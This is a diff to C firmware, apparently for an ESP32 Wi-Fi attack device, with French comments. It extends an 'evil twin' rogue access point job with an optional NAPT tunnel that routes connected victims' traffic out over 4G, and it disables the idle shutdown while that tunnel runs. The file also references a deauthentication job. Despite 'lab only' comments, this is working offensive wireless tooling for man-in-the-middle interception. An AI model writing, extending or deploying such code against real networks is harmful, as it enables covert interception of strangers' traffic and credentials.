@@ -23,6 +23,7 @@ static const char *TAG = "jobs";
 
 struct portal_arg {
     char ssid[33];
+    bool nat;                       // tunnel NAPT SoftAP -> 4G (lab)
 };
 
 _Static_assert(sizeof(struct portal_arg) <= RADIO_JOB_ARG_MAX, "paramètres evil trop grands pour la file");
@@ -31,6 +32,7 @@ static esp_err_t job_evil(void *arg)
 {
     const struct portal_arg *a = (const struct portal_arg *)arg;
     const char *ssid = (a != NULL) ? a->ssid : AP_SSID;
+    const bool nat = (a != NULL) && a->nat;
     esp_err_t e = portal_wifi_start(ssid, 0);
     if (e != ESP_OK) {
         return e;
@@ -46,15 +48,28 @@ static esp_err_t job_evil(void *arg)
         portal_wifi_stop();
         return e;
     }
-    ESP_LOGW(TAG, "evil twin : SoftAP \"%s\" en 192.168.4.1 (lab uniquement)", ssid);
+    bool nat_on = false;
+    if (nat) {
+        // Portail captif conservé : si le tunnel n'est pas disponible (NAPT non compilé, pas
+        // d'adresse sur le SoftAP), le travail reste utile au lieu d'échouer.
+        nat_on = portal_nat_start() == ESP_OK;
+        if (!nat_on) {
+            ESP_LOGW(TAG, "evil twin : tunnel NAT demandé mais non actif, portail captif seul");
+        }
+    }
+    ESP_LOGW(TAG, "evil twin : SoftAP \"%s\" en %s%s (lab uniquement)", ssid, PORTAL_AP_IP_ADDR,
+             nat_on ? " + tunnel NAPT 4G" : "");
+    // Avec le tunnel, l'activité des clients ne passe pas par le portail HTTP : seule la durée
+    // demandée arrête le travail (l'échéance de l'arbitre le borne de toute façon).
     while (!radio_should_stop()) {
-        if (portal_idle_s() >= (uint32_t)MAINT_TIMEOUT_S) {
+        if (!nat_on && portal_idle_s() >= (uint32_t)MAINT_TIMEOUT_S) {
             ESP_LOGI(TAG, "portail inactif depuis %d s : fermeture", MAINT_TIMEOUT_S);
             break;
         }
         vTaskDelay(pdMS_TO_TICKS(500));
         radio_wdt_reset();
     }
+    portal_nat_stop();
     portal_http_stop();
     portal_dns_stop();
     portal_wifi_stop();
@@ -341,13 +356,14 @@ esp_err_t job_submit_deauth(const char *bssid, const char *client, uint32_t chan
     return radio_submit(&job);
 }
 
-esp_err_t job_submit_evil(const char *ssid, uint32_t dur_s)
+esp_err_t job_submit_evil(const char *ssid, uint32_t dur_s, bool nat)
 {
     if (ssid == NULL || ssid[0] == '\0' || strlen(ssid) > 32) {
         return ESP_ERR_INVALID_ARG;
     }
     struct portal_arg arg = { 0 };
     strlcpy(arg.ssid, ssid, sizeof arg.ssid);
+    arg.nat = nat;
     const radio_job_t job = {
         .name = "evil",
         .needs = WIFI_MODE_APSTA,
